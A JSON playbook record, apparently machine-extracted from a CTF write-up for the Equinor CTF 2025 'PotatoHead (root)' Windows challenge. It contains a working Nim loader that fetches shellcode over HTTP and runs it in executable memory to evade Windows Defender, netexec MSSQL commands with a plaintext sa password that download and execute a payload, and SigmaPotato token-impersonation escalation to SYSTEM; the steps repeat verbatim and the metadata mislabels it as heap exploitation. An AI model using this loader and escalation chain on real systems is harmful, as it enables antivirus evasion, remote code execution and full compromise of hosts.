@@ -1,0 +1,263 @@
+{
+  "id": "ept-team-equinor-ctf-2025-a7ff4dd1c0ca",
+  "technique_id": "TECH-7884359BB22B3DBF",
+  "name": "PotatoHead (root)",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "heap_exploitation",
+  "platform": "Equinor CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "1. Upload loader/agent to machine using mssql 2. Abuse SeImpersonatePrivilege using a potato to spawn a new process as SYSTEM 3. Read the flag",
+  "concept": "1. Upload loader/agent to machine using mssql 2. Abuse SeImpersonatePrivilege using a potato to spawn a new process as SYSTEM 3. Read the flag",
+  "objective": "Reproduce the documented solution for PotatoHead (root) and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Bypassing defender",
+    "Bypassing defender (command 2)",
+    "Bypassing defender (command 3)",
+    "Privilege escalation"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "EPT{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ept-team/equinor-ctf-2025",
+    "url": "https://github.com/ept-team/equinor-ctf-2025/blob/98ff144e0fb6b99be4d85ddb6eaa17aa6a81568d/writeups/boot2root/PotatoHead%20(root)/RumbleInTheJungle/README.md",
+    "author": "ept-team",
+    "license": "not stated",
+    "path": "writeups/boot2root/PotatoHead (root)/RumbleInTheJungle/README.md",
+    "commit": "98ff144e0fb6b99be4d85ddb6eaa17aa6a81568d",
+    "retrieved_at": "2026-11-27T10:09:32.958602+00:00",
+    "content_sha256": "11919627921ae1ef67d2dc38b3e4152e47dbbe2d26d533ff7ac646548cb612c9",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "7d80322bfeb87c382fc401d4b2d04a011f19b27bde4f1b092e52b0ff29aa9e13",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/ept-team/equinor-ctf-2025/blob/98ff144e0fb6b99be4d85ddb6eaa17aa6a81568d/writeups/boot2root/PotatoHead%20(root)/RumbleInTheJungle/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ept-team/equinor-ctf-2025/blob/98ff144e0fb6b99be4d85ddb6eaa17aa6a81568d/writeups/boot2root/PotatoHead%20(root)/RumbleInTheJungle/README.md"
+  ],
+  "source_repository": "ept-team/equinor-ctf-2025",
+  "author": "ept-team",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:09:32.958640+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "PotatoHead (root)",
+      "heap_exploitation",
+      "Equinor CTF 2025"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "bypassing-defender",
+      "phase": "exploitation",
+      "title": "Bypassing defender",
+      "action": "Getting a better shell on the box was not as simple as simply requesting a reverse shell with PowerShell or uploading an agent. This was due to Windows Defender actively blocking and removing files it deemed suspicious. I wanted to use a C2 framework with an open-source agent to further explore the machine. However, Defender did not like this. To bypass this issue, one possible solution is to split the agent's execution into two stages. The first stage, a loader, fetches the agent from a differe",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import winim\nimport winim/lean\nimport httpclient\nfunc toByteSeq*(str: string): seq[byte] {.inline.} =\n    @(str.toOpenArrayByte(0, str.high))\nproc DownloadExecute(url:string):void=\n    var client = newHttpClient()\n    var response: string = client.getContent(url)\n    \n    var shellcode: seq[byte] = toByteSeq(response)\n    let tProcess = GetCurrentProcessId()\n    var pHandle: HANDLE = OpenProcess(PROCESS_ALL_ACCESS, FALSE, tProcess)\n    \n    let rPtr = VirtualAllocEx(pHandle,NULL,cast[SIZE_T](len(shellcode)),0x3000,PAGE_EXECUTE_READ_WRITE)\ndefer: CloseHandle(pHandle)\n    copyMem(rPtr, addr shellcode[0], len(shellcode))\n    let f = cast[proc(){.nimcall.}](rPtr)\n    f()\nwhen defined(windows):\n    when isMainModule:\n        DownloadExecute(\"http://{target_ip}:8000/b\")",
+      "language": "nim",
+      "tool": "",
+      "expected": "",
+      "next_step": "Privilege escalation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "bypassing-defender-command-2",
+      "phase": "exploitation",
+      "title": "Bypassing defender (command 2)",
+      "action": "Getting a better shell on the box was not as simple as simply requesting a reverse shell with PowerShell or uploading an agent. This was due to Windows Defender actively blocking and removing files it deemed suspicious. I wanted to use a C2 framework with an open-source agent to further explore the machine. However, Defender did not like this. To bypass this issue, one possible solution is to split the agent's execution into two stages. The first stage, a loader, fetches the agent from a differe",
+      "purpose": "",
+      "precondition": "",
+      "command": "└─$ nim c -d:mingw -d:danger -d:strip --opt:size \"loader.nim\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Privilege escalation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "bypassing-defender-command-3",
+      "phase": "exploitation",
+      "title": "Bypassing defender (command 3)",
+      "action": "Getting a better shell on the box was not as simple as simply requesting a reverse shell with PowerShell or uploading an agent. This was due to Windows Defender actively blocking and removing files it deemed suspicious. I wanted to use a C2 framework with an open-source agent to further explore the machine. However, Defender did not like this. To bypass this issue, one possible solution is to split the agent's execution into two stages. The first stage, a loader, fetches the agent from a differe",
+      "purpose": "",
+      "precondition": "",
+      "command": "└─$ python3 -m http.server\n└─$ nxc mssql {target_ip} -u sa -p RLFXT0PpAtk2IAyB1xKnuaFaqDX --local-auth -x 'curl http://{target_ip}:8000/a -o %TEMP%\\a.exe'\n└─$ nxc mssql {target_ip} -u sa -p RLFXT0PpAtk2IAyB1xKnuaFaqDX --local-auth -x '%TEMP%\\a.exe'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Privilege escalation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "privilege-escalation",
+      "phase": "privilege_escalation",
+      "title": "Privilege escalation",
+      "action": "Historically, if you have the SeImpersonatePrivilege as a user on Windows you will be able to elevate your privileges to SYSTEM, as evidenced by the numerous \"potato\" implementations. Fortunately, we have this privilege in our current user context, which should allow us to abuse the some of these vulnerabilities. A newer \"potato\" option for this exploit is SigmaPotato, an extension of GodPotato. This tool leverages vulnerabilities in the rpcss service, which runs as the SYSTEM user. Additional d\n\nDocumented artifact:\n$ whoami /priv\n\nPRIVILEGES INFORMATION\n----------------------\nPrivilege Name                Description                               State\n============================= ========================================= ========\nSeAssignPrimaryTokenPrivilege Replace a process level token             Disabled\nSeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled\nSeChangeNotifyPrivilege       Bypass traverse checking                  Enabled\nSeManageVolumePrivilege       Perform volume maintenance tasks          Enabled\nSeImpersonatePrivilege        Impersonate a client after authentication Enabled\nSeCreateGlobalPrivilege       Create global objects                     Enabled\nSeIncreaseWorkingSetPrivilege Increase a process working set            Disabled",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[+] Starting Pipe Server...\n[+] Created Pipe Name: \\\\.\\pipe\\SigmaPotato\\pipe\\epmapper\n[+] Pipe Connected!\n[+] Impersonated Client: NT AUTHORITY\\NETWORK SERVICE\n[+] Searching for System Token...\n[+] PID: 936 | Token: <REDACTED_SECRET> | User: NT AUTHORITY\\SYSTEM\n[+] Found System Token: True\n[+] Duplicating Token...\n[+] New Token Handle: 4904\n[+] Current Command Length: 21 characters\n[+] Creating Process via 'CreateProcessAsUserW'\n[+] Process Started with PID: 5936",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "privilege-escalation-command-2",
+      "phase": "privilege_escalation",
+      "title": "Privilege escalation (command 2)",
+      "action": "Historically, if you have the SeImpersonatePrivilege as a user on Windows you will be able to elevate your privileges to SYSTEM, as evidenced by the numerous \"potato\" implementations. Fortunately, we have this privilege in our current user context, which should allow us to abuse the some of these vulnerabilities. A newer \"potato\" option for this exploit is SigmaPotato, an extension of GodPotato. This tool leverages vulnerabilities in the rpcss service, which runs as the SYSTEM user. Additional d\n\nDocumented artifact:\ninline_assembly {\"assembly_name\":\"SigmaPotato.exe\",\"assembly_arguments\":\"\"%TEMP%\\a.exe\"\"}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[+] Starting Pipe Server...\n[+] Created Pipe Name: \\\\.\\pipe\\SigmaPotato\\pipe\\epmapper\n[+] Pipe Connected!\n[+] Impersonated Client: NT AUTHORITY\\NETWORK SERVICE\n[+] Searching for System Token...\n[+] PID: 936 | Token: <REDACTED_SECRET> | User: NT AUTHORITY\\SYSTEM\n[+] Found System Token: True\n[+] Duplicating Token...\n[+] New Token Handle: 4904\n[+] Current Command Length: 21 characters\n[+] Creating Process via 'CreateProcessAsUserW'\n[+] Process Started with PID: 5936",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "bypassing-defender",
+      "phase": "exploitation",
+      "title": "Bypassing defender",
+      "action": "Getting a better shell on the box was not as simple as simply requesting a reverse shell with PowerShell or uploading an agent. This was due to Windows Defender actively blocking and removing files it deemed suspicious. I wanted to use a C2 framework with an open-source agent to further explore the machine. However, Defender did not like this. To bypass this issue, one possible solution is to split the agent's execution into two stages. The first stage, a loader, fetches the agent from a differe",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import winim\nimport winim/lean\nimport httpclient\nfunc toByteSeq*(str: string): seq[byte] {.inline.} =\n    @(str.toOpenArrayByte(0, str.high))\nproc DownloadExecute(url:string):void=\n    var client = newHttpClient()\n    var response: string = client.getContent(url)\n    \n    var shellcode: seq[byte] = toByteSeq(response)\n    let tProcess = GetCurrentProcessId()\n    var pHandle: HANDLE = OpenProcess(PROCESS_ALL_ACCESS, FALSE, tProcess)\n    \n    let rPtr = VirtualAllocEx(pHandle,NULL,cast[SIZE_T](len(shellcode)),0x3000,PAGE_EXECUTE_READ_WRITE)\ndefer: CloseHandle(pHandle)\n    copyMem(rPtr, addr shellcode[0], len(shellcode))\n    let f = cast[proc(){.nimcall.}](rPtr)\n    f()\nwhen defined(windows):\n    when isMainModule:\n        DownloadExecute(\"http://{target_ip}:8000/b\")",
+      "language": "nim",
+      "tool": "",
+      "expected": "",
+      "next_step": "Privilege escalation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "bypassing-defender-command-2",
+      "phase": "exploitation",
+      "title": "Bypassing defender (command 2)",
+      "action": "Getting a better shell on the box was not as simple as simply requesting a reverse shell with PowerShell or uploading an agent. This was due to Windows Defender actively blocking and removing files it deemed suspicious. I wanted to use a C2 framework with an open-source agent to further explore the machine. However, Defender did not like this. To bypass this issue, one possible solution is to split the agent's execution into two stages. The first stage, a loader, fetches the agent from a differe",
+      "purpose": "",
+      "precondition": "",
+      "command": "└─$ nim c -d:mingw -d:danger -d:strip --opt:size \"loader.nim\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Privilege escalation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "bypassing-defender-command-3",
+      "phase": "exploitation",
+      "title": "Bypassing defender (command 3)",
+      "action": "Getting a better shell on the box was not as simple as simply requesting a reverse shell with PowerShell or uploading an agent. This was due to Windows Defender actively blocking and removing files it deemed suspicious. I wanted to use a C2 framework with an open-source agent to further explore the machine. However, Defender did not like this. To bypass this issue, one possible solution is to split the agent's execution into two stages. The first stage, a loader, fetches the agent from a differe",
+      "purpose": "",
+      "precondition": "",
+      "command": "└─$ python3 -m http.server\n└─$ nxc mssql {target_ip} -u sa -p RLFXT0PpAtk2IAyB1xKnuaFaqDX --local-auth -x 'curl http://{target_ip}:8000/a -o %TEMP%\\a.exe'\n└─$ nxc mssql {target_ip} -u sa -p RLFXT0PpAtk2IAyB1xKnuaFaqDX --local-auth -x '%TEMP%\\a.exe'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Privilege escalation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "privilege-escalation",
+      "phase": "privilege_escalation",
+      "title": "Privilege escalation",
+      "action": "Historically, if you have the SeImpersonatePrivilege as a user on Windows you will be able to elevate your privileges to SYSTEM, as evidenced by the numerous \"potato\" implementations. Fortunately, we have this privilege in our current user context, which should allow us to abuse the some of these vulnerabilities. A newer \"potato\" option for this exploit is SigmaPotato, an extension of GodPotato. This tool leverages vulnerabilities in the rpcss service, which runs as the SYSTEM user. Additional d\n\nDocumented artifact:\n$ whoami /priv\n\nPRIVILEGES INFORMATION\n----------------------\nPrivilege Name                Description                               State\n============================= ========================================= ========\nSeAssignPrimaryTokenPrivilege Replace a process level token             Disabled\nSeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled\nSeChangeNotifyPrivilege       Bypass traverse checking                  Enabled\nSeManageVolumePrivilege       Perform volume maintenance tasks          Enabled\nSeImpersonatePrivilege        Impersonate a client after authentication Enabled\nSeCreateGlobalPrivilege       Create global objects                     Enabled\nSeIncreaseWorkingSetPrivilege Increase a process working set            Disabled",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[+] Starting Pipe Server...\n[+] Created Pipe Name: \\\\.\\pipe\\SigmaPotato\\pipe\\epmapper\n[+] Pipe Connected!\n[+] Impersonated Client: NT AUTHORITY\\NETWORK SERVICE\n[+] Searching for System Token...\n[+] PID: 936 | Token: <REDACTED_SECRET> | User: NT AUTHORITY\\SYSTEM\n[+] Found System Token: True\n[+] Duplicating Token...\n[+] New Token Handle: 4904\n[+] Current Command Length: 21 characters\n[+] Creating Process via 'CreateProcessAsUserW'\n[+] Process Started with PID: 5936",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "privilege-escalation-command-2",
+      "phase": "privilege_escalation",
+      "title": "Privilege escalation (command 2)",
+      "action": "Historically, if you have the SeImpersonatePrivilege as a user on Windows you will be able to elevate your privileges to SYSTEM, as evidenced by the numerous \"potato\" implementations. Fortunately, we have this privilege in our current user context, which should allow us to abuse the some of these vulnerabilities. A newer \"potato\" option for this exploit is SigmaPotato, an extension of GodPotato. This tool leverages vulnerabilities in the rpcss service, which runs as the SYSTEM user. Additional d\n\nDocumented artifact:\ninline_assembly {\"assembly_name\":\"SigmaPotato.exe\",\"assembly_arguments\":\"\"%TEMP%\\a.exe\"\"}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[+] Starting Pipe Server...\n[+] Created Pipe Name: \\\\.\\pipe\\SigmaPotato\\pipe\\epmapper\n[+] Pipe Connected!\n[+] Impersonated Client: NT AUTHORITY\\NETWORK SERVICE\n[+] Searching for System Token...\n[+] PID: 936 | Token: <REDACTED_SECRET> | User: NT AUTHORITY\\SYSTEM\n[+] Found System Token: True\n[+] Duplicating Token...\n[+] New Token Handle: 4904\n[+] Current Command Length: 21 characters\n[+] Creating Process via 'CreateProcessAsUserW'\n[+] Process Started with PID: 5936",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python",
+    "file",
+    "crackmapexec"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:09:33.799225+00:00",
+  "updated_at": "2026-11-27T10:09:33.799239+00:00"
+}
